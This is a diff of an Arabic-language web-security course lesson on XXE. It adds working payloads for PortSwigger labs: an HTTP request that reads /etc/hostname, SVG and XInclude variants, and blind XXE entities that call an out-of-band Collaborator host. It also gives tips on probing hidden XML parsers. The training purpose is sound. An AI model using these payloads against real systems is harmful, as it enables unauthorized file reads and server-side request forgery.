@@ -88,10 +88,48 @@ flowchart LR
 - **في المختبرات (`LAB-010`):** طبّق تمارين `PortSwigger XXE` داخل بيئة التدريب المعزولة.
 - **ضابط سلامة:** لا تختبر كيانات توسع الموارد (`Billion Laughs / DoS`) ولا تسحب ملفات أسرار حقيقية على أنظمة الإنتاج؛ اقتصر على أقل تحقق مصرح به وفق `ROE`.
 
-## خطوات التطبيق العملية
+## خطوات التطبيق العملية وطلبات `XML` الخام (`LAB-010` — `PortSwigger`)
 
-1. أكمل الدروس التمهيدية لقسم `XXE` في `PortSwigger Academy` (`LAB-010`).
-2. راجع في مشروع `Python` تجريبي محلي كيف تمنع `defusedxml` تحليل مستند يحوي `DOCTYPE`.
+1. **مسبار `XXE` الكلاسيكي داخل المختبر (`Exploiting XXE using external entities to retrieve files`):**
+
+```http
+POST /product/stock HTTP/1.1
+Host: lab.web-security-academy.net
+Content-Type: application/xml
+
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE foo [ <!ENTITY xxe SYSTEM "file:///etc/hostname"> ]>
+<stockCheck>
+  <productId>&xxe;</productId>
+  <storeId>1</storeId>
+</stockCheck>
+```
+
+*(في المختبر استبدل المسار بالملف المطلوب حسب نص المختبر؛ في البرامج الحية التزم بـ `OOB` غير مدمر عبر `Collaborator` أو `hostname` فقط إن سمحت سياسة `ROE`).*
+
+2. **حيل تحويل الصيغة والسطوح الخفية التي تغفل عنها الأدوات الآلية:**
+   - **تبديل `Content-Type`:** على أي نقطة `POST /api/...` تقبل `JSON`، جرّب تغيير `Content-Type: application/json` إلى `application/xml` وإرسال جسم `XML` مع `<!DOCTYPE>` في `Repeater`. كثير من أطر `Java/Spring` و`.NET` القديمة تفعّل محلل `XML` تلقائيًا!
+   - **رفع ملف `SVG` (مثل مختبر `PortSwigger: Exploiting XXE via image file upload`):**
+```xml
+<?xml version="1.0" standalone="yes"?>
+<!DOCTYPE test [ <!ENTITY xxe SYSTEM "file:///etc/hostname"> ]>
+<svg width="128px" height="128px" xmlns="http://www.w3.org/2000/svg">
+  <text font-size="16" x="0" y="16">&xxe;</text>
+</svg>
+```
+   - **ملفات `DOCX`/`XLSX`:** فكّ ضغط `.docx` عبر `unzip`، عدّل `word/document.xml` بإدراج `ENTITY` يشير إلى نطاق `Collaborator` الخاص بك، ثم أعد ضغطه وارفع الملف لميزة "تحويل/معاينة المستند" — نفس نمط **`HackerOne #836877`** (استخراج `XXE` عبر ملف/بيانات `XMP` أو مستندات يُعالجها الخادم في الخلفية).
+   - **`XInclude` (عندما لا تتحكم في الجذر الكامل للـ `XML` بل يُدمَج مدخلك داخل مستند `SOAP`):**
+```xml
+<foo xmlns:xi="http://www.w3.org/2001/XInclude">
+  <xi:include parse="text" href="file:///etc/hostname"/>
+</foo>
+```
+   - **`Blind XXE` عبر `Burp Collaborator` أو `Interactsh`:** إذا لم يعكس الخادم قيمة `&xxe;` في الاستجابة، استخدم كيانًا يطلب نطاقك الفريد `http://UNIQUE.oastify.com/probe` أو **Parameter Entity** (`<!ENTITY % xxe SYSTEM "http://UNIQUE.oastify.com/dtd"> %xxe;`) لرصد طلب `DNS`/`HTTP` وارد.
+
+3. **مزالق `Triage` وحالات الحافة:**
+   - إثبات `DNS lookup` وحده من `Blind XXE` قد يُصنَّف `Low/Medium`؛ للحصول على تصنيف دقيق في المختبر أو `BBP` (حسب `ROE`)، اربطه بملف `DTD` خارجي يؤكد قراءة بيانات محايدة أو `SSRF` فعلي داخل البنية المسموح اختبارها.
+   - `XXE` عبر `SVG` لا يُعاد عرضه كصورة `rasterized` لا يُنتج نصًا مرئيًا؛ استعمل `Collaborator` لرصد استجابة المحلل الخادمي (`Apache Batik`, `libxml2`, `ImageMagick`).
+   - **قائمة الصيّاد السريعة (`60-Second Checklist`) للسطوح المنسية:** عند رؤية رفع صورة رمزية أو استيراد `RSS`/`OPML`/`SAML`/`SOAP`/`XLS`/`PDF` أو نقطة `POST /api/...` قديمة بـ `Spring`/`Java`, اختبر **ثلاثًا معًا**: `Content-Type: application/xml`, ملف `SVG` يحمل `<!ENTITY>` نحو `Collaborator`, و`XInclude` داخل حقل نصي في رسائل `SOAP`؛ فكثيرًا ما يُحظَر `DOCTYPE` في الواجهة الأمامية وتنجو `XInclude` أو معالجة المستندات الخلفية (`Worker Queue`)!
 
 ## المختبر ورابطه وطريقة تشغيله
 
@@ -115,11 +153,11 @@ flowchart LR
 
 ## مصادر مرجعية محققة
 
-- `SRC-0023`: [OWASP Top 10:2025](http://owasp.org/Top10/2025).
-- `SRC-0033`: [OWASP SSRF Prevention Cheat Sheet](http://cheatsheetseries.owasp.org/cheatsheets/Server_Side_Request_Forgery_Prevention_Cheat_Sheet.html).
+- `SRC-0023`: [OWASP Top 10:2025](https://owasp.org/Top10/2025).
+- `SRC-0033`: [OWASP SSRF Prevention Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/Server_Side_Request_Forgery_Prevention_Cheat_Sheet.html).
 - `SRC-0045`: [OWASP XXE Prevention Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/XML_External_Entity_Prevention_Cheat_Sheet).
 - `SRC-0063`: [PortSwigger Web Security Academy](https://portswigger.net/web-security/all-materials).
 
 ## شرط الإتقان القابل للقياس
 
-تُعد متقنًا لهذا الدرس إذا استطعت: (1) شرح الأخطار الثلاثة لـ `XXE`، (2) تسمية 4 مواضع خفية لمعالجة `XML`، (3) سرد قواعد التشديد الأربع من `SRC-0045`، و(4) تحقيق `>= 4/5` في [self-check.md](self-check.md).
+تُعد متقنًا لهذا الدرس (`Hunting-First`) إذا استطعت: (1) حلّ مختبري **`XXE` الكلاسيكي** و**`SVG` أو `Blind XXE (OOB)`** في [LAB-010](../../../02_labs/remote/LAB-010/brief.md) (`Solved`) مع حفظ طلب `HTTP` الخام ودليل `Collaborator`/الاستجابة، (2) اختبار تبديل `Content-Type` و`XInclude` كفرضية فحص قياسية، (3) توثيق تقرير موجز يميّز بين `Classic` و`Blind XXE` *(خطوات تعطيل `DTD`/`XInclude` إضافة اختيارية +1)*، و(4) تحقيق `>= 4/5` في [self-check.md](self-check.md).
